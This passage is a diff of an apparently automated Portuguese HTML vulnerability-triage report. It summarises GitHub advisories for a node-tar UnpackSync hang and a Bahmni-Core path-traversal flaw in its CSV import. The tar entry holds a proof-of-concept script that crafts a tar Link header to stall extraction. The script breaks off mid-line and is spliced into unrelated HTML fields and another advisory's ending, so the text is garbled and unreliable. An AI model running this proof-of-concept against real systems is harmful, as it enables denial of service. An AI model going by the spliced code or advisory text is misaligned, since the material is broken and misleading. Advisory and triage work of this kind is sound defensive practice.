-`UnpackSync[CHECKFS]` (src/unpack.ts:901) performs the same work but never calls `[PEND]()`, yet `UnpackSync` does not override `[ONERROR]`, so it inherits the async handler that unconditionally calls `[UNPEND]()` on any non-`CwdError` entry failure. A single failing entry therefore drives `PENDING` to `-1`. Because `[MAYBECLOSE]` requires exactly `0`, the negative counter permanently suppresses `end` / `finish` / `close`. (A separate fall-through in the same method, a missing `return` after the `rmdir` branch at src/unpack.ts:953-954, double-invokes `MAKEFS` on a directory-replacement entry, producing two warnings and `PENDING = -2`.)
-
-### PoC
-Validated on source main @ 2a22bfc and against the published npm package `tar@7.5.22`, Node v24.19.0.
-
-```js
-// npm i tar@7.5.22 ; node poc.cjs
-const { Header, x } = require(&#x27;tar&#x27;); const fs = require(&#x27;fs&#x27;)
-const dir = &#x27;/tmp/sync-hang&#x27;; fs.rmSync(dir,{recursive:true,force:true}); fs.mkdirSync(dir,{recursive:true})
-const b = Buffer.alloc(512)
-new Header({ path:&#x27;ln&#x27;, type:&#x27;Link&#x27;, linkpath:&#x27;nonexistent&#x27;, size:0, mode:0o644 }).encode(b,0)
-const u = x({ sync: true, cwd: dir })          // the UnpackSync stream
-let ended = false; const warns = []
-u.on(&#x27;end&#x27;, ()=&gt;ended=true); u.on(&#x27;finish&#x27;, ()=&gt;ended=true); u.on(&#x27;warn&#x27;</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140252 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-25mm-r35j-6hgm'>Consultar fonte: GitHub Security Advisories</a></p></section><section style='border:1px solid #dce2ea;padding:16px;margin:12px 0'><h3>CVE-2026-63194 — Bahmni-Core: Path traversal enables arbitrary file write via admin CSV import</h3><p><b>Descrição:</b> ### Impact
-Insufficient validation of input paths during the admin CSV import process allows for potential arbitrary file write.
-
-### Patches
-Patches should be applied to bahmnicore-omod versions 0.93 and above.
-
-### Workarounds
-1. On the ingress-controller or proxy block/restrict access to /openmrs/ws/rest/v1/bahmnicore/admin/upload/* onto trusted IP addresses. 
-2. Until application of the patched version, remove access to Bahmni frontend &quot;Admin Page&quot; and also review list of user access, although the backend API is still exposed. 
-3. Audit Access: Review and restrict access to the Admin CSV import to only essential personnel. 
-4. Monitor Logs: Closely monitor system and application logs for unusual activity, particularly around data-access and file-upload endpoints.</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-63194 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-pmw7-2mfv-4592'>Consultar fonte: GitHub Security Advisories</a></p></section><h2>Estado das fontes</h2><ul><li>CISA KEV: OK — 0 registros</li><li>NVD: FALHA — RuntimeError: NVD HTTP 404: </li><li>GitHub Security Advisories: OK — 79 registros</li></ul><p style='font-size:12px;color:#687386'>A classificação é uma triagem automatizada. Confirme versões e exposição no ambiente antes de executar mudanças.</p></main></body></html>
+3. A GNU long-linkname (`K` / `NextFileHasLongLinkpath`) entry assigning a hierarchical link</p><p><b>Produtos:</b> Não informado na fonte</p><p><b>Versões:</b> Consultar versões e CPE na fonte original</p><p><b>Exploração ativa:</b> Não confirmado</p><p><b>Correção:</b> Não informado na fonte</p><p><b>Ação recomendada:</b> Manter em acompanhamento e verificar se o produto existe no ambiente.</p><p><b>Hunting:</b> Pesquisar CVE-2026-140251 nos logs de firewall, EDR, servidores e telemetria disponível.</p><p><b>Fontes:</b> GitHub Security Advisories</p><p><a href='https://github.com/advisories/GHSA-98v3-7xjr-fg83'>Consultar fonte: GitHub Security Advisories</a></p></section><h2>Estado das fontes</h2><ul><li>CISA KEV: OK — 0 registros</li><li>NVD: FALHA — RuntimeError: NVD HTTP 404: </li><li>GitHub Security Advisories: OK — 53 registros</li></ul><p style='font-size:12px;color:#687386'>A classificação é uma triagem automatizada. Confirme versões e exposição no ambiente antes de executar mudanças.</p></main></body></html>
